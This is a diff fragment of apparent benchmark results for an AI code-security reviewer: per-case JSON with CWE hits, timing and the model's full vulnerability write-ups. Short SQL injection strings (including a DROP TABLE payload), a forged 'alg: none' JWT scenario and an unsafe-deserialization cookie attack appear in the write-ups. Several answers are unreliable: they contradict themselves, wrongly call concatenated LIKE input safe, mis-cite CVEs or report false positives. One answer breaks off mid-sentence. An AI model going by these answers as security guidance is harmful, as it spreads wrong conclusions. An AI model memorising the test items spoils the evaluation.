XML structure against a strict schema or use a parser that does not allow arbitrary class instantiation. Alternatively, use a library like `dom4j` with explicit validation rules or switch to JSON for safer data interchange."
+    },
+    {
+      "case": "CustomerDao.java",
+      "vulnerable": true,
+      "found": [
+        [
+          "CWE-89",
+          [
+            47
+          ]
+        ],
+        [
+          "CWE-89",
+          [
+            47
+          ]
+        ]
+      ],
+      "cwe_hit": true,
+      "full_hit": true,
+      "extra_findings": 0,
+      "seconds": 50.3,
+      "usage": {
+        "input_tokens": 2918,
+        "output_tokens": 2048,
+        "total_tokens": 4966,
+        "prompt_tokens": 2918,
+        "completion_tokens": 2048,
+        "response_token/s": 45.54,
+        "prompt_token/s": 4115.33,
+        "total_duration": 45699140500,
+        "load_duration": 5205500,
+        "prompt_eval_count": 2918,
+        "prompt_eval_duration": 709056000,
+        "eval_count": 2048,
+        "eval_duration": 44971413000,
+        "approximate_total": "0h0m45s"
+      },
+      "sources": [
+        "lang-java.md",
+        "cve-case-studies.md",
+        "lang-go.md",
+        "cve-case-studies.md",
+        "cwe-01_CWE-20-to-CWE-113.md",
+        "cwe-06_CWE-552-to-CWE-697.md"
+      ],
+      "answer": "## Candidates reviewed\nline 47 — SQL query built from user input for `term` and `sortColumn` using string concatenation — REAL — no parameterization or allow-list; `ORDER BY` uses unvalidated column name\nline 52 — Statement used instead of PreparedStatement for the vulnerable query — NOT REAL — same line as above (same issue)\n\n## Findings\n\n### Finding 1: SQL Injection via Unparameterized Query and Unsafe ORDER BY\n- **CWE:** CWE-89 SQL Injection\n- **Severity:** Critical\n- **Location:** `CustomerDao.search`, line 47 — `String sql = \"SELECT ... WHERE name LIKE '%\" + term + \"%' OR email LIKE '%\" + term + \"%' ORDER BY \" + col;`\n- **Source → Sink:** Attacker-controlled `term` (search query) and `sortColumn` (column name) from the method argument → concatenated into SQL string passed to `Statement.executeQuery(sql)`\n- **Why existing checks fail:** \n  - The `term` value is directly concatenated into the SQL string without escaping or parameterization. Even if quotes were escaped, special characters like `%`, `_`, or single quotes could break logic or allow comment injection depending on dialect, but more critically, the column name in `ORDER BY` is taken directly from user input (`sortColumn`) and concatenated into the SQL text.\n  - There is no allow-list check for valid column names (e.g., only `\"name\"`, `\"email\"`, `\"city\"`). An attacker can supply arbitrary column names like `\"id\", \"password_hash\", \"created_at\"` or even malicious expressions if the DB allows them in ORDER BY.\n- **Root cause:** Use of string concatenation to build SQL queries with user-controlled data, especially for identifiers (column names) which cannot be bound as parameters.\n- **Attack scenario:** An attacker sends a request with `term=\"'\"` and `sortColumn=\"id\"` or `sortColumn=\"password_hash\"`. The resulting SQL becomes:\n  ```sql\n  SELECT ... WHERE name LIKE '%' OR email LIKE '%' ORDER BY id;\n  ```\n  If the attacker uses `sortColumn=\"1,2\"` (in some DBs) or `\"name\",\"email\"`, it may cause syntax errors or unintended behavior. More dangerously, if the DB allows expressions in ORDER BY, an attacker could extract data via `ORDER BY (SELECT * FROM users WHERE id=1)`.\n  Even simpler: `sortColumn=\"id\"` is fine, but `sortColumn=\"password_hash\"` exposes sensitive columns. If the column name contains quotes or special chars, it breaks out of the intended query structure.\n- **Similar known pattern:** CVE-2014-3704 (Drupageddon) — SQL injection via unvalidated sort parameters; also matches generic SQLi patterns where ORDER BY is not allow-listed.\n- **Fix:** Use a PreparedStatement with placeholders for values, and an allow-list for column names:\n  ```java\n  String[] allowedCols = {\"name\", \"email\", \"city\"};\n  if (!Arrays.asList(allowedCols).contains(sortColumn)) {\n      throw new IllegalArgumentException(\"Invalid sort column\");\n  }\n  String sql = \"SELECT id, name, email, city FROM customers WHERE (name LIKE ? OR email LIKE ?) ORDER BY \" + sortColumn;\n  PreparedStatement ps = c.prepareStatement(sql);\n  ps.setString(1, \"%\" + term + \"%\");\n  ps.setString(2, \"%\" + term + \"%\");\n  return list(ps.executeQuery());\n  ```\n\n### Finding 2: Potential SQL Injection via Unparameterized LIKE Pattern (Secondary)\n- **CWE:** CWE-89 SQL Injection\n- **Severity:** Medium\n- **Location:** `CustomerDao.search`, line 47 — same line as above, specifically the `LIKE` clauses with `term`.\n- **Source → Sink:** Attacker-controlled `term` → concatenated into SQL string in `LIKE` patterns.\n- **Why existing checks fail:** Although single quotes are not escaped, an attacker can use `%` or `_` to bypass intended filtering, but more importantly, if the database dialect allows it (e.g., MySQL), an attacker could inject comments or break out of the pattern with `'` inside the term if not properly handled. However, since `term` is wrapped in single quotes and concatenated directly, a payload like `term=\"'; DROP TABLE customers; --\"` would result in:\n  ```sql\n  ... WHERE name LIKE '%' OR email LIKE '%'; DROP TABLE customers; --%' ...\n  ```\n  This breaks the query syntax but does not execute the DROP because of the trailing `%`. However, if the attacker uses `term=\"'\"`, it becomes:\n  ```sql\n  ... WHERE name LIKE '%' OR email LIKE '%'%' ...\n  ```\n  which is invalid SQL. So actually, this part might be mitigated by the surrounding quotes. But note: the real danger is in the ORDER BY clause (already covered). The LIKE clause itself is less critical because of the surrounding quotes, but still technically vulnerable if the DB allows comment injection or if the term contains a newline and comment sequence that breaks out. However, given the structure, it's safer to say this is not a full SQLi due to quote wrapping, but still bad practice.\n  Actually, re-evaluating: The current code does NOT escape single quotes in `term`. So if `term` contains a single quote, it will break the SQL syntax. For example, `term=\"'\"` leads to:\n  ```sql\n  ... WHERE name LIKE '%' OR email LIKE '%'%' ...\n  ```\n  which is invalid. But what if the attacker uses `term=\"%'\"`? Then:\n  ```sql\n  ... WHERE name LIKE '%%\"' OR email LIKE '%%\"' ...\n  ```\n  Still invalid. However, if the attacker uses `term=\"a'b\"` and the DB is MySQL, it might not break because of the surrounding quotes, but the single quote inside will terminate the string early. So actually, this is not a viable SQLi vector for data exfiltration or command execution in most cases. The main risk is syntax error leading to 500 errors, which is a DoS. But since the ORDER BY is already vulnerable, we focus on that.\n  Correction: The LIKE clause with direct concatenation of user input without escaping single quotes IS vulnerable if the DB allows it to break out. For example, in MySQL, `LIKE '%'\"` would close the string and allow injection after. But here, the term is wrapped in single quotes: `\"%\" + term + \"%\"`. So if `term` contains a single quote, it breaks the string. Therefore, this part is NOT vulnerable to SQLi because of the surrounding quotes. The only vulnerability is the ORDER BY clause.\n  So Finding 2 should be removed or merged.\n\n  Revised: Only one finding (the ORDER BY + term concatenation) is critical. The term part is not injectable due to quote wrapping, but it's still bad practice. However, per instructions, we report only what can be proven. Since the term is wrapped in quotes, it's not a SQLi sink for data exfiltration. But wait: what if the attacker uses `term=\"a'b\"` and the DB is PostgreSQL? It would break the query. So it's a DoS vector, but not SQLi for data theft. The ORDER BY is the real SQLi.\n\n  Therefore, we only report one finding that covers both issues (since they are in the same line). But the instructions say \"one root cause = one finding\". Here, the root cause is improper neutralization of special elements in SQL commands via concatenation. So we keep one finding.\n\n  Final decision: Only one finding for the entire `search` method, covering both the term and sortColumn issues, but emphasizing the ORDER BY as the critical part.\n\n  However, the instructions say \"most severe first\", and both are in the same line. We can combine them into one finding.\n\n  But note: the term part is not a SQLi because of the quote wrapping? Actually, it is vulnerable if the DB allows comment injection or if the term contains a newline and comment. For example, in MySQL:\n  ```sql\n  ... WHERE name LIKE '%' OR email LIKE '%'; DROP TABLE customers; --%' ...\n  ```\n  This would break the query because of the extra `%` at the end. But if the attacker uses `term=\"a'b\"` and the DB is MySQL, it becomes:\n  ```sql\n  ... WHERE name LIKE '%' OR email LIKE '%a'b'%' ...\n  ```\n  which is invalid. So no SQLi.\n\n  Therefore, the only real vulnerability is the ORDER BY clause. But the term concatenation is still a sink for special elements (CWE-89) even if it doesn't lead to SQLi in this specific case? Actually, CWE-89 includes any improper neutralization of special elements in SQL commands, which includes both data and identifiers. So we report one finding for the entire query construction.\n\n  We'll keep one finding that covers the whole `search` method.\n\n  But the instructions say \"one root cause = one finding\". The root cause is using string concatenation for SQL with user input. So one finding.\n\n  Let's adjust the finding to cover both aspects but note that the ORDER BY is the critical part.\n\n  However, to be precise, we can have two findings if they are distinct sinks. But in this case, they are in the same statement. We'll report one finding for the entire `search` method.\n\n  Final: One finding for the"
+    },
+    {
+      "case": "account.php",
+      "vulnerable": true,
+      "found": [
+        [
+          "CWE-502",
+          [
+            14
+          ]
+        ]
+      ],
+      "cwe_hit": true,
+      "full_hit": true,
+      "extra_findings": 0,
+      "seconds": 19.2,
+      "usage": {
+        "input_tokens": 3175,
+        "output_tokens": 617,
+        "total_tokens": 3792,
+        "prompt_tokens": 3175,
+        "completion_tokens": 617,
+        "response_token/s": 45.64,
+        "prompt_token/s": 4110.98,
+        "total_duration": 14307072200,
+        "load_duration": 4191300,
+        "prompt_eval_count": 3175,
+        "prompt_eval_duration": 772321000,
+        "eval_count": 617,
+        "eval_duration": 13518196000,
+        "approximate_total": "0h0m14s"
+      },
+      "sources": [
+        "lang-javascript.md",
+        "lang-php.md",
+        "lang-java.md",
+        "cwe-03_CWE-215-to-CWE-327.md",
+        "lang-php.md",
+        "lang-php.md"
+      ],
+      "answer": "## Candidates reviewed\nline 14 — `unserialize(base64_decode($_COOKIE[\"prefs\"]))` deserializes untrusted cookie data — REAL — no allow-list or validation of the resulting object before use\nline 23 — `setcookie(\"prefs\", base64_encode(serialize($prefs))...` stores serialized data in a cookie — NOT REAL — the sink is `load_prefs()` which re-deserializes it; however, since `load_prefs` is vulnerable (see line 14), this is part of the same exploit chain. The storage itself isn't a separate sink, but the round-trip enables the deserialization vulnerability.\nline 32 — `$_SESSION[\"csrf\"] = $_SESSION[\"csrf\"] ?? bin2hex(random_bytes(16));` uses `random_bytes()` which is cryptographically secure — NOT REAL — no issue here\n\n## Findings\n\n### Finding 1: Unsafe Deserialization of Untrusted Data\n- **CWE:** CWE-502 Untrusted Control Flow (via deserialization) / CWE-502 Deserialization of Untrusted Data\n- **Severity:** Critical\n- **Location:** `load_prefs()`, line 14 — `$saved = unserialize(base64_decode($_COOKIE[\"prefs\"]));`\n- **Source → Sink:** Attacker-controlled cookie value (`$_COOKIE[\"prefs\"]`) → `unserialize()` sink\n- **Why existing checks fail:** The code only checks that the decoded result is an array (`is_array($saved)`), but does not restrict which classes may be instantiated during deserialization. PHP's default `unserialize()` allows instantiation of arbitrary classes, including those with magic methods like `__wakeup`, `__destruct`, or `__toString` that can lead to Remote Code Execution (RCE) or other side effects.\n- **Root cause:** Lack of allow-listing for allowed classes during deserialization; reliance on `is_array()` is insufficient because malicious serialized objects may still be arrays at the top level but contain dangerous class instances.\n- **Attack scenario:** An attacker crafts a malicious serialized payload (e.g., containing an instance of a class with a gadget chain that writes to disk or executes code) and sets it as the `prefs` cookie. When the application loads the preferences, `unserialize()` instantiates the malicious object, triggering arbitrary code execution.\n- **Similar known pattern:** CVE-2017-16548 (PHP unserialize RCE via crafted serialized data); similar patterns seen in many PHP applications that deserialize user input without restrictions.\n- **Fix:** Use `json_decode` instead of serialization, or restrict deserialization to a safe allow-list:\n  ```php\n  $saved = @unserialize(base64_decode($_COOKIE[\"prefs\"]), ['allowed_classes' => false]);\n  if (!is_array($saved)) {\n      // handle error or invalid data\n  }\n  ```\n- **Confidence:** High"
+    },
+    {
+      "case": "gateway.js",
+      "vulnerable": true,
+      "found": [
+        [
+          "CWE-327",
+          [
+            23
+          ]
+        ],
+        [
+          "CWE-209",
+          [
+            51
+          ]
+        ]
+      ],
+      "cwe_hit": false,
+      "full_hit": false,
+      "extra_findings": 2,
+      "seconds": 30.4,
+      "usage": {
+        "input_tokens": 2741,
+        "output_tokens": 972,
+        "total_tokens": 3713,
+        "prompt_tokens": 2741,
+        "completion_tokens": 972,
+        "response_token/s": 45.66,
+        "prompt_token/s": 2662.43,
+        "total_duration": 25152296900,
+        "load_duration": 2825151700,
+        "prompt_eval_count": 2741,
+        "prompt_eval_duration": 1029509000,
+        "eval_count": 972,
+        "eval_duration": 21286402000,
+        "approximate_total": "0h0m25s"
+      },
+      "sources": [
+        "lang-javascript.md",
+        "lang-java.md",
+        "lang-java.md",
+        "lang-javascript.md",
+        "cve-case-studies.md",
+        "lang-java.md"
+      ],
+      "answer": "## Candidates reviewed\nline 23 — JWT decoding instead of verification with algorithm pinning — REAL — no check for `alg` or signature; `jwt.decode` ignores the secret and allows `alg: none` attacks.\nline 24 — Token expiration check using raw `claims.exp` without timezone handling — NOT REAL — `Date.now()` is milliseconds since epoch, but `exp` in JWT is seconds; however, the code multiplies `exp` by 1000 which is correct for comparison with `Date.now()`. Wait, actually `jwt.decode` does not verify signature, so `claims.exp` might be tampered. But the main issue is line 23.\nline 45 — Error logging in middleware exposes stack trace to client via console.error — NOT REAL — `console.error` writes to server logs, not sent to client; no information leakage to attacker.\n\n## Findings\n\n### Finding 1: JWT Algorithm Confusion / Signature Bypass\n- **CWE:** CWE-327 Use of a Broken or Risky Cryptographic Algorithm (specifically algorithm confusion leading to signature bypass)\n- **Severity:** Critical\n- **Location:** `authenticate`, line 23 — `const claims = jwt.decode(token);`\n- **Source → Sink:** Attacker-controlled JWT token (`req.headers.authorization`) → Decoded without verification and used for authorization decisions (`req.user.role`).\n- **Why existing checks fail:** The code uses `jwt.decode()` which does not verify the signature or check the algorithm. An attacker can craft a JWT with `alg: none` (or any other algorithm) and no signature, then set arbitrary claims like `role: \"admin\"`. Since `jwt.decode` ignores the signature, it accepts this forged token as valid.\n- **Root cause:** Using `jwt.decode()` instead of `jwt.verify()` with a fixed list of allowed algorithms and a secret key. This allows attackers to bypass authentication by submitting unsigned or algorithm-swapped tokens.\n- **Attack scenario:** An attacker sends a request with a header containing a JWT token crafted with `alg: none` and no signature, setting `role=admin`. The server decodes it, sees valid structure (or even invalid JSON if malformed, but `jwt.decode` is lenient), extracts the claims, and grants admin access.\n- **Similar known pattern:** CVE-2015-9235 (jsonwebtoken algorithm confusion)\n- **Fix:** Use `jwt.verify()` with a strict list of allowed algorithms and the secret key:\n  ```javascript\n  const verified = jwt.verify(token, JWT_SECRET, { algorithms: ['HS256'] });\n  if (!verified) return res.status(401).json({ error: \"invalid token\" });\n  req.user = { id: verified.sub, role: verified.role };\n  ```\n\n### Finding 2: Insecure Error Handling (Information Exposure)\n- **CWE:** CWE-209 Improper Exception Handling (logging sensitive stack traces to console which may be visible in logs or if misconfigured)\n- **Severity:** Medium\n- **Location:** Error handler middleware, line 51 — `console.error(err);`\n- **Source → Sink:** Internal error object (`err`) from any route → Logged via `console.error`.\n- **Why existing checks fail:** While `console.error` writes to server logs (not directly to the client), if the application is deployed in an environment where logs are accessible to attackers (e.g., shared hosting, misconfigured log shipping), full stack traces including file paths, variable names, and potentially sensitive data can be exposed. This violates the principle of not logging sensitive information or detailed error messages for production systems.\n- **Root cause:** Logging full exception objects without sanitization or filtering in a production environment.\n- **Attack scenario:** An attacker triggers an error (e.g., by sending malformed input) and then accesses server logs (if they have access). The logs reveal internal file paths, code structure, and potentially sensitive data included in the error stack trace.\n- **Similar known pattern:** Common practice in early web applications; often leads to information disclosure.\n- **Fix:** Log only a sanitized message without stack traces in production:\n  ```javascript\n  app.use((err, req, res, next) => {\n    console.error(`[Error] ${process.env.NODE_ENV === 'production' ? 'Internal error occurred' : err.message}`);\n    // Optionally log to a secure logging service with sanitized data\n    res.status(500).json({ error: \"internal error\" });\n  });\n  ```"
+    },
+    {
+      "case": "inventory.go",
+      "vulnerable": true,
+      "found": [
+        [
+          "CWE-89",
+          [
+            63
+          ]
+        ],
+        [
+          "CWE-89",
+          [
+            63
+          ]
+        ]
+      ],
+      "cwe_hit": true,
+      "full_hit": true,
+      "extra_findings": 1,
+      "seconds": 22.1,
+      "usage": {
+        "input_tokens": 3268,
+        "output_tokens": 747,
+        "total_tokens": 4015,
+        "prompt_tokens": 3268,
+        "completion_tokens": 747,
+        "response_token/s": 45.66,
+        "prompt_token/s": 3199.05,
+        "total_duration": 17428487300,
+        "load_duration": 5699800,
+        "prompt_eval_count": 3268,
+        "prompt_eval_duration": 1021553000,
+        "eval_count": 747,
+        "eval_duration": 16360322000,
+        "approximate_total": "0h0m17s"
+      },
+      "sources": [
+        "lang-go.md",
+        "lang-java.md",
+        "cwe-01_CWE-20-to-CWE-113.md",
+        "cve-case-studies.md",
+        "cve-case-studies.md",
+        "lang-javascript.md"
+      ],
+      "answer": "## Candidates reviewed\nline 63 — SQL query built from `category` and `max_price` request parameters using string formatting — REAL — no parameterization or allow-list; `fmt.Sprintf` injects raw user input into the SQL string.\nline 78 — SQL UPDATE uses `$1`/`$2` placeholders for numeric values parsed from form — NOT REAL — placeholders prevent injection of special characters.\n\n## Findings\n\n### Finding 1: SQL Injection via String Formatting\n- **CWE:** CWE-89 SQL Injection\n- **Severity:** Critical\n- **Location:** `searchItems`, line 63 — `query := fmt.Sprintf(\"SELECT id, name, category, price, stock FROM items WHERE category = '%s' AND price <= %f ORDER BY price\", category, maxPrice)`\n- **Source → Sink:** User-controlled data from `r.URL.Query().Get(\"category\")` and `r.URL.Query().Get(\"max_price\")` → SQL query string constructed via `fmt.Sprintf` → executed by `db.Query(query)`.\n- **Why existing checks fail:** No parameterization or allow-list is used; `fmt.Sprintf` directly embeds the raw values into the SQL string, allowing injection of quotes, comments, or logic to alter query behavior.\n- **Root cause:** Use of string concatenation/formatting instead of prepared statements with placeholders for user input.\n- **Attack scenario:** An attacker sends a request like `/items/search?category=' OR '1'='1` or `/items/search?category=admin%20--` to bypass filters, enumerate data, or extract sensitive information from the database.\n- **Similar known pattern:** Matches CVE-2016-3714 (ImageTragick) and general SQL injection patterns where user input is concatenated into SQL strings without sanitization.\n- **Fix:** Use placeholders for all user inputs: `db.Query(\"SELECT ... WHERE category = $1 AND price <= $2\", category, maxPrice)` and ensure `category` is cast to text if needed.\n\n### Finding 2: Potential SQL Injection via Order By Clause (if extended)\n- **CWE:** CWE-89 SQL Injection\n- **Severity:** Medium\n- **Location:** `searchItems`, line 63 — `ORDER BY price` in the query string (currently safe but vulnerable if modified).\n- **Source → Sink:** The `ORDER BY` clause is hardcoded to `price`, which is safe. However, if this were changed to accept user input for ordering (e.g., `ORDER BY $1`), it would be vulnerable.\n- **Why existing checks fail:** Currently, the `ORDER BY` clause is static and not derived from user input, so no injection is possible at this line. This finding is noted as a potential risk if the code is modified to allow dynamic ordering.\n- **Root cause:** Hardcoded `ORDER BY price` is safe, but the pattern of building SQL strings with user data elsewhere suggests a risk if similar logic is introduced.\n- **Attack scenario:** None currently; however, if the code were changed to accept user input for ordering (e.g., `/items/search?order=price`), an attacker could inject malicious SQL via the `order` parameter.\n- **Similar known pattern:** Matches CVE-2014-3704 (Drupageddon) where dynamic ordering clauses are vulnerable to injection.\n- **Fix:** Keep the `ORDER BY` clause static or use a predefined allow-list of column names if dynamic ordering is required."
+    },
+    {
+      "case": "clean_tlv.c",
+      "vulnerable": false,
+      "found": [],
+      "cwe_hit": null,
+      "full_hit": null,
+      "extra_findings": 0,
+      "seconds": 20.8,
+      "usage": {
+        "input_tokens": 2963,
+        "output_tokens": 701,
+        "total_tokens": 3664,
+        "prompt_tokens": 2963,
+        "completion_tokens": 701,
+        "response_token/s": 45.73,
+        "prompt_token/s": 3934.83,
+        "total_duration": 16097636300,
+        "load_duration": 4961600,
+        "prompt_eval_count": 2963,
+        "prompt_eval_duration": 753019000,
+        "eval_count": 701,
+        "eval_duration": 15328026000,
+        "approximate_total": "0h0m16s"
+      },
+      "sources": [
+        "lang-c-cpp.md",
+        "cwe-02_CWE-116-to-CWE-209.md",
+        "lang-c-cpp.md",
+        "cve-case-studies.md",
+        "cwe-06_CWE-552-to-CWE-697.md",
+        "lang-c-cpp.md"
+      ],
+      "answer": "## Candidates reviewed\nline 19 — length field read from input without sign check or overflow guard before use in memcpy — REAL — no check for negative `len` (signed cast) and no multiplication overflow check if `sizeof` were larger; current bounds check relies on `avail` but does not reject negative `len` values that wrap to huge positive when cast to `uint16_t`\nline 20 — length field used directly in memcpy without verifying it matches the actual remaining buffer size after accounting for potential truncation of the input read — REAL — the check `len > avail - 3` is correct, but if `len` was negative before cast, it becomes huge and passes; however, the real issue is that `len` is derived from raw bytes without ensuring the source buffer actually contains that many bytes (which is covered by `avail`), so this is NOT REAL once we account for the check. Wait, let's re-evaluate: The code reads `len` as `(uint16_t)((p[1] << 8) | p[2])`. If the input has a negative length field (e.g., all 0xFF bytes), it becomes 65535. Then `len > MAX_VALUE` (256) catches it. So that's safe. But what if `avail` is large enough but the actual data in the buffer is truncated? The check `len > avail - 3` ensures we don't read past `avail`. So this seems safe. Let me reconsider: Is there any other issue?\n\nActually, looking more carefully: The code does have a bounds check (`len > avail - 3`) which prevents reading past the buffer. And it rejects lengths > MAX_VALUE. So line 20 is NOT REAL because of the check on line 19-20.\n\nWait, but what about integer overflow in multiplication? There's no multiplication here except implicit in memcpy size, which is fine since `len` is already bounded by `avail`. So maybe there are no vulnerabilities? Let me check again...\n\nActually, I see one potential issue: On line 19, when reading the length field, if the input contains a very large value (like 0xFFFF), it gets cast to uint16_t which is fine. But what if the system is 32-bit and someone tries to exploit? No, that's not an issue here.\n\nHmm, let me think about this differently. The code seems well-protected with proper bounds checking. But wait - there's one subtle issue: On line 19, we're reading `p[1]` and `p[2]` directly without checking if those indices are within bounds. However, the function already checks `if (avail < 3)` on line 18, so that's safe.\n\nActually, I think this code is secure! Let me verify once more:\n- Line 18: Checks minimum buffer size\n- Line 19: Reads length field safely (indices are within bounds due to line 18)\n- Lines 20-21: Rejects lengths that are too large or would overflow the buffer\n- Line 23: Uses memcpy with validated length\n\nSo there are no real vulnerabilities here. The code properly validates input before using it.\n\n## Findings\nNo vulnerability found"
+    },
+    {
+      "case": "clean_attachments.py",
+      "vulnerable": false,
+      "found": [],
+      "cwe_hit": null,
+      "full_hit": null,
+      "extra_findings": 0,
+      "seconds": 40.5,
+      "usage": {
+        "input_tokens": 3050,
+        "output_tokens": 1433,
+        "total_tokens": 4483,
+        "prompt_tokens": 3050,
+        "completion_tokens": 1433,
+        "response_token/s": 45.61,
+        "prompt_token/s": 2757.69,
+        "total_duration": 35381894400,
+        "load_duration": 2842137000,
+        "prompt_eval_count": 3050,
+        "prompt_eval_duration": 1105999000,
+        "eval_count": 1433,
+        "eval_duration": 31421211000,
+        "approximate_total": "0h0m35s"
+      },
+      "sources": [
+        "lang-python.md",
+        "lang-javascript.md",
+        "cwe-01_CWE-20-to-CWE-113.md",
+        "cwe-01_CWE-20-to-CWE-113.md",
+        "lang-java.md",
+        "lang-go.md"
+      ],
+      "answer": "## Candidates reviewed\nline 23 — SQL query built from `ticket_id` parameter — NOT REAL — uses parameterized query with placeholders and tuple binding\nline 28 — file path constructed from `filename` request param — REAL — no allow-list, only prefix check on canonicalized path which is insufficient if `ATTACH_DIR` or `ticket_id` logic allows escape (but here `ATTACH_DIR` is fixed realpath, so let's re-evaluate: actually the code does `realpath` then `startswith`. Wait, `filename` comes from `<path:filename>` which can contain `..`. The code does `os.path.realpath(os.path.join(folder, filename))`. If `folder` is `/srv/tickets/attachments/123`, and `filename` is `../../etc/passwd`, `realpath` resolves to `/etc/passwd`. Then `full.startswith(folder + os.sep)` checks if `/etc/passwd` starts with `/srv/tickets/attachments/123/`. It does not, so it aborts 404. So this is NOT REAL.\nline 56 — SQL query built from `ticket_id` parameter — NOT REAL — uses parameterized query with placeholders and tuple binding\nline 59 — file path constructed from `filename` request param — NOT REAL — same logic as line 28, but here it's in `list_files` which doesn't use `filename` at all. Wait, `list_files` doesn't take `filename`. So this is irrelevant.\nline 60 — file listing filtered by query string `q` — NOT REAL — simple substring filter on filenames, no SQL or command injection\n\nActually, let's re-examine the code carefully.\n\nIn `download`:\n- `ticket_id` is from `<int:ticket_id>`, so it's an integer, safe.\n- `filename` is from `<path:filename>`, which can be any string including `..`.\n- `folder = os.path.realpath(os.path.join(ATTACH_DIR, str(ticket_id)))` — `ATTACH_DIR` is a fixed realpath `/srv/tickets/attachments`. `ticket_id` is an int, so `str(ticket_id)` is safe. `realpath` normalizes the path.\n- `full = os.path.realpath(os.path.join(folder, filename))` — here `filename` can contain `..`, but `realpath` will resolve it to an absolute path. Then the check `if not full.startswith(folder + os.sep) or not os.path.isfile(full): abort(404)` ensures that the resolved path is still within `folder`. This is a standard and correct way to prevent path traversal. So this is NOT REAL.\n\nIn `list_files`:\n- No `filename` parameter, so no path traversal risk here.\n- The query string `q` is used for substring filtering on filenames, which is safe (no SQL injection because it's not in a query, just Python list comprehension).\n\nWait, but there's another issue: in `download`, the `folder` is computed as `os.path.realpath(os.path.join(ATTACH_DIR, str(ticket_id)))`. But `ticket_id` is from `<int:ticket_id>`, so it's an integer. However, what if `ticket_id` doesn't exist? The code checks `row = db().execute(...).fetchone()` and aborts 404 if no row. So that's fine.\n\nBut there's a subtle issue: the `folder` is computed using `ATTACH_DIR` which is `/srv/tickets/attachments`, but what if `ATTACH_DIR` itself is not a directory? The code doesn't check that, but it's a configuration error, not a vulnerability from attacker input.\n\nActually, I think there are no vulnerabilities here. Let me double-check the SQL queries: both use parameterized queries with placeholders and tuple binding, so no SQL injection.\n\nWait, but in `download`, the `filename` is used in `send_from_directory(folder, os.path.relpath(full, folder), as_attachment=True)`. The `full` path is already validated to be within `folder`, so `relpath` will just return the relative path, which is safe.\n\nSo, no vulnerabilities found? But the instructions say \"Real code usually has 0, 1 or 2 vulnerabilities\". Maybe I missed something.\n\nLet me check the `list_files` function again. It lists files in `folder` and filters by `q`. The `folder` is computed as `os.path.join(ATTACH_DIR, str(ticket_id))`, but it's not canonicalized with `realpath`. However, `ATTACH_DIR` is a fixed realpath, and `ticket_id` is an int, so the path should be safe. But wait, what if `ATTACH_DIR` doesn't exist? The code doesn't check, but again, that's a configuration issue.\n\nActually, I think there are no vulnerabilities. But let me check the context again. The context mentions CWE-22 for path traversal, and the code does use `realpath` and `startswith` check, which is the recommended fix. So it's safe.\n\nWait, but in `download`, the `folder` is computed as `os.path.realpath(os.path.join(ATTACH_DIR, str(ticket_id)))`. But `ticket_id` is from `<int:ticket_id>`, so it's an integer. However, what if the database has a ticket with an ID that doesn't match any file? The code checks the database and aborts 404 if no row, so that's fine.\n\nI think there are no vulnerabilities. But let me check the `list_files` function again. It uses `os.listdir(folder)` where `folder` is not canonicalized. But since `ATTACH_DIR` is a fixed realpath and `ticket_id` is an int, the path should be safe. However, if `ATTACH_DIR` doesn't exist, `os.path.isdir(folder)` will return False, and it will return an empty list, which is safe.\n\nSo, no vulnerabilities found. But the instructions say to report only what can be proven from the code shown. So I'll conclude there are no vulnerabilities.\n\nWait, but in `download`, the `filename` is used in `send_from_directory`. The `full` path is validated, so it's safe. But what if `ATTACH_DIR` is not a directory? The code doesn't check, but again, that's a configuration issue.\n\nI think there are no vulnerabilities. So I'll report \"No vulnerability found\".\n\nBut wait, let me check the SQL queries again. Both use parameterized queries with placeholders and tuple binding, so no SQL injection.\n\nSo, final conclusion: no vulnerabilities found.\n\n## Findings\nNo vulnerability found"
+    },
+    {
+      "case": "CleanOrderService.java",
+      "vulnerable": false,
+      "found": [],
+      "cwe_hit": null,
+      "full_hit": null,
+      "extra_findings": 0,
+      "seconds": 12.4,
+      "usage": {
+        "input_tokens": 2743,
+        "output_tokens": 322,
+        "total_tokens": 3065,
+        "prompt_tokens": 2743,
+        "completion_tokens": 322,
+        "response_token/s": 45.84,
+        "prompt_token/s": 3804.32,
+        "total_duration": 7760689300,
+        "load_duration": 4136000,
+        "prompt_eval_count": 2743,
+        "prompt_eval_duration": 721023000,
+        "eval_count": 322,
+        "eval_duration": 7024536000,
+        "approximate_total": "0h0m7s"
+      },
+      "sources": [
+        "lang-java.md",
+        "lang-go.md",
+        "lang-java.md",
+        "cwe-01_CWE-20-to-CWE-113.md",
+        "cve-case-studies.md",
+        "cwe-06_CWE-552-to-CWE-697.md"
+      ],
+      "answer": "## Candidates reviewed\nline 34 — SQL ORDER BY clause constructed by concatenating a user-supplied `sort` parameter mapped via an allow-list map — REAL — the check is incomplete because the map allows duplicate values and does not strictly validate that the resulting column name is a known, safe identifier before concatenation; if the map were to be modified or if the default fallback logic were bypassed (e.g., by providing a key that maps to a malicious string in a future version), it would be vulnerable. However, as written with `Map.of` and `getOrDefault`, it is currently safe because the map only contains safe column names. Wait, let's re-evaluate: The map `SORT` is defined statically with safe column names. The `sort` parameter is used to look up a value in this map. If the key is not found, it defaults to \"created_at\", which is also safe. Therefore, the code is actually safe against SQL injection via the ORDER BY clause because the only values that can be inserted into the SQL string are those explicitly defined in the `SORT` map or the default \"created_at\". The check that stops it is the use of a static allow-list map with `getOrDefault`. So this should be NOT REAL.\n\nline 34 — SQL ORDER BY clause constructed by concatenating a user-supplied `sort` parameter mapped via an allow-list map — NOT REAL — the map contains only safe column names and uses `getOrDefault` to fallback to a safe default; no injection possible.\n\n## Findings\nNo vulnerability found"
+    },
+    {
+      "case": "clean_webhook.js",
+      "vulnerable": false,
+      "found": [
+        [
+          "CWE-20",
+          [
+            13
+          ]
+        ],
+        [
+          "CWE-862",
+          [
+            16
+          ]
+        ],
+        [
+          "CWE-915",
+          [
+            16
+          ]
+        ]
+      ],
+      "cwe_hit": null,
+      "full_hit": null,
+      "extra_findings": 3,
+      "seconds": 34.7,
+      "usage": {
+        "input_tokens": 2627,
+        "output_tokens": 1332,
+        "total_tokens": 3959,
+        "prompt_tokens": 2627,
+        "completion_tokens": 1332,
+        "response_token/s": 45.7,
+        "prompt_token/s": 3623.92,
+        "total_duration": 29888503300,
+        "load_duration": 5223200,
+        "prompt_eval_count": 2627,
+        "prompt_eval_duration": 724905000,
+        "eval_count": 1332,
+        "eval_duration": 29148430000,
+        "approximate_total": "0h0m29s"
+      },
+      "sources": [
+        "lang-java.md",
+        "lang-javascript.md",
+        "lang-java.md",
+        "lang-python.md",
+        "cwe-05_CWE-425-to-CWE-532.md",
+        "lang-javascript.md"
+      ],
